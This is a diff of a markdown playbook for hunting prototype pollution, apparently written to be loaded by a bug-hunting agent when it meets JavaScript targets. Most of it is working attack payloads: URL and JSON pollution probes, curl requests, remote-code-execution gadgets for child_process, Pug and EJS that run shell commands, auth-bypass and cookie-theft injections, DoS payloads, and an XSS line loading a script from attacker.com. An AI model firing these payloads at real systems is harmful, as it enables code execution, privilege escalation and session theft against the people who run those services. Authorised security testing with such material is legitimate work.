@@ -1,187 +1,118 @@
-# Hunt: Prototype Pollution
+# Prototype Pollution
 
-## Overview
+## Trigger
+Load when target is a JavaScript-heavy web app, Node.js API, or uses `_.merge`, `$.extend`, `Object.assign` patterns with user-controlled keys.
 
-Prototype pollution lets attackers modify `Object.prototype`, which is inherited by all JavaScript objects. Affects:
-- **Client-side**: XSS, DOM-based attacks
-- **Server-side**: RCE, auth bypass, DoS (Node.js)
+## Phase 1 — Client-Side Detection
+```javascript
+// In browser console: check if prototype is pollutable via URL/params
+?__proto__[test]=polluted
+?constructor[prototype][test]=polluted
+?__proto__.test=polluted
 
-## Client-Side Testing
+// Verify: Object.prototype.test → "polluted"
 
-### Detection via URL Parameters
+// Common payload delivery vectors
+# URL query params
+https://target.com/search?__proto__[admin]=true
 
-```
-# Try polluting via query string
-https://target.com/?__proto__[test]=argus
-https://target.com/?__proto__.test=argus
-https://target.com/?constructor.prototype.test=argus
+# JSON body
+{"__proto__": {"admin": true}}
+{"constructor": {"prototype": {"admin": true}}}
 
-# After loading page, check in console:
-{}['test']     # → 'argus'? Prototype polluted!
-```
-
-### Detection via URL Fragment / Hash
-
-```
-https://target.com/#__proto__[test]=argus
-https://target.com/#?__proto__[test]=argus
+# Nested merge patterns
+{"a": {"b": {"__proto__": {"polluted": "yes"}}}}
 ```
 
-### Detection via JSON in Body
-
+## Phase 2 — Server-Side Detection (Node.js)
 ```json
-{"__proto__": {"test": "argus"}}
-{"constructor": {"prototype": {"test": "argus"}}}
-{"__proto__.test": "argus"}
+// Test via JSON POST bodies — targets using lodash _.merge, deepmerge, etc.
+POST /api/settings
+{"__proto__":{"polluted":"yes"}}
+
+POST /api/merge  
+{"constructor":{"prototype":{"shell":"bash","NODE_OPTIONS":"--require /proc/self/fd/0"}}}
+
+// Timing-based blind detection
+{"__proto__":{"__defineGetter__":"alert(1)"}}
 ```
 
-After sending, check if `{}['test']` returns `argus`.
+## Phase 3 — Gadget Chains for Impact Escalation
 
-### Detection via Merge/Extend Functions
-
-```javascript
-// Vulnerable pattern (lodash.merge, jQuery.extend, _.extend)
-$.extend(true, {}, JSON.parse(userInput));
-
-// Or Object.assign vulnerability (less common)
-Object.assign({}, JSON.parse(userInput));
-```
-
-## Client-Side Exploitation
-
-### XSS via Prototype Pollution
+### RCE via child_process gadget
+```json
+// Works against apps using child_process.spawn with vulnerable merge
+{
+  "__proto__": {
+    "shell": "bash",
+    "env": {"BASH_ENV": "id > /tmp/pwned"},
+    "stdio": [0, 1, 2]
+  }
+}
 
 ```
-# If app uses innerHTML, eval, or similar with polluted properties:
+
+### Template engine gadgets
+```json
+// Pug/Jade template engine RCE
+{"__proto__":{"block":{"type":"Text","line":"process.mainModule.require('child_process').execSync('id')"}}}
+
+// EJS engine
+{"__proto__":{"outputFunctionName":"a=process.mainModule.require;b=a('child_process').execSync;b('id')"}}
+```
+
+### Auth bypass gadgets
+```json
+{"__proto__":{"admin":true}}
+{"__proto__":{"isAdmin":true,"role":"admin","authenticated":true}}
+
+{"__proto__":{"sessionID":"hijacked"}}
+```
+
+### XSS via DOM clobbering
+```
 ?__proto__[innerHTML]=<img src=x onerror=alert(1)>
-?__proto__[value]=<svg onload=alert(1)>
-
-# Angular-specific
-?__proto__[ng-app]=
-?__proto__[constructor.prototype.ngIf]=1
-
-# DomPurify bypass (older versions)
-?__proto__[FORCE_BODY]=1
+?__proto__[href]=javascript:alert(document.domain)
+?__proto__[src]=//attacker.com/xss.js
 ```
 
-### Cookie Theft via Pollution
-
-```javascript
-// If app does:
-let opts = {};
-opts.path = userInput.path;
-document.cookie = "session=" + token + "; path=" + opts.path;
-
-// Pollute:
-?__proto__[path]=/ ; document.cookie="stolen="+document.cookie
-```
-
-## Server-Side Testing (Node.js)
-
-### Via JSON Request Body
-
+## Phase 4 — Automated Scanning
 ```bash
-curl -X POST https://target.com/api/endpoint \
-  -H "Content-Type: application/json" \
-  -d '{"__proto__": {"isAdmin": true}}'
+# ppmap — dedicated prototype pollution scanner
+ppmap --input "https://target.com"
 
-# Or via constructor
-curl -X POST https://target.com/api/endpoint \
-  -H "Content-Type: application/json" \
-  -d '{"constructor": {"prototype": {"isAdmin": true}}}'
+# Manual burp approach
+# 1. Send all JSON POST requests to Repeater
+# 2. Add "__proto__" key to every object
+# 3. Watch for reflected values, errors, behavior changes
 ```
 
-### Auth Bypass via Pollution
-
-```bash
-# If server checks:
-# if (user.isAdmin) { ... }
-# And isAdmin is never set for regular users
-
-# Pollute Object.prototype.isAdmin = true
-# → all objects inherit isAdmin: true
-
-curl -X POST https://target.com/api/users \
-  -H "Authorization: Bearer REGULAR_USER_TOKEN" \
-  -H "Content-Type: application/json" \
-  -d '{"__proto__": {"isAdmin": true}}'
+## Phase 5 — Mass Assignment Chaining
+```json
+// Step 1: pollute prototype
+{"__proto__":{"padmin":true}}
+// Step 2: register new user (inherits prototype property)
+POST /register {"username":"attacker","password":"test"}
 ```
 
-### RCE via Pollution (Lodash pre-4.17.21, merge)
+## Verification Gates
+1. Confirm `Object.prototype.polluted === "yes"` via reflection or error
+2. Identify gadget chain relevant to app stack
+3. Demonstrate impact: RCE > auth bypass > XSS > info leak
+4. Test both `__proto__` and `constructor.prototype` paths
 
-```bash
-# Pollute shell option in child_process.exec calls
-curl -X POST https://target.com/api/endpoint \
-  -H "Content-Type: application/json" \
-  -d '{
-    "__proto__": {
-      "shell": "node",
-      "NODE_OPTIONS": "--inspect=0.0.0.0:1337"
-    }
-  }'
-```
+## Severity Matrix
+| Impact | Severity |
+|---|---|
+| RCE via child_process gadget | Critical |
+| Auth bypass / privilege escalation | High–Critical |
+| XSS via DOM pollution | Medium–High |
+| DoS via property override | Medium |
+| Reflected pollution (no gadget) | Low~Medium |
 
-### DoS via Pollution
-
-```bash
-# Pollute toString or valueOf to break all string operations
-curl -X POST https://target.com/api/endpoint \
-  -d '{"__proto__": {"toString": null}}'
-
-# Pollute JSON.stringify behavior
-curl -X POST https://target.com/api/endpoint \
-  -d '{"__proto__": {"toJSON": null}}'
-```
-
-## Finding Prototype Pollution in JS Source
-
-```javascript
-// Vulnerable patterns to search for in JS:
-grep -r "merge\|extend\|assign\|clone\|parse\|set" *.js | grep -i "proto\|constructor"
-
-// Lodash (older): _.merge, _.mergeWith, _.defaultsDeep
-// jQuery: $.extend(true, ...)
-// Hoek (older): hoek.merge
-// deepmerge: merge()
-```
-
-## Gadget Chains
-
-Prototype pollution alone is a source. Need a "gadget" to sink it:
-
-```javascript
-// Gadget 1: innerHTML
-element.innerHTML = options.template;  // → XSS via __proto__.template
-
-// Gadget 2: script src
-let src = options.cdn || defaults.cdn;
-script.src = src;  // → load attacker script via __proto__.cdn
-
-// Gadget 3: eval
-let fn = options.callback;
-if (fn) eval(fn);  // → RCE via __proto__.callback
-
-// Gadget 4: child_process
-exec(cmd, {shell: options.shell});  // → RCE via __proto__.shell
-```
-
-## Tools
-
-```bash
-# PPScan — automated client-side detection
-node ppscanner.js --url https://target.com
-
-# Burp Extension: Server-Side Prototype Pollution Scanner
-
-# Manual: Use browser console after each URL variation
-```
-
-## Severity Calibration
-
-| Scenario | Severity |
-|----------|----------|
-| Client-side → XSS | High |
-| Server-side → auth bypass (isAdmin) | Critical |
-| Server-side → RCE | Critical |
-| Server-side → DoS | Medium |
-| Prototype pollution confirmed, no gadget found | Medium |
+## Vulnerable Libraries (Known)
+- lodash < 4.17.19 (`_.merge`, `_.defaultsDeep`, `_.set`)
+- jQuery < 3.4.0 (`$.extend(true, ...)`)
+- hoek < 4.2.1, < 5.0.3
+- minimist < 1.2.6
+- flat < 5.0.1
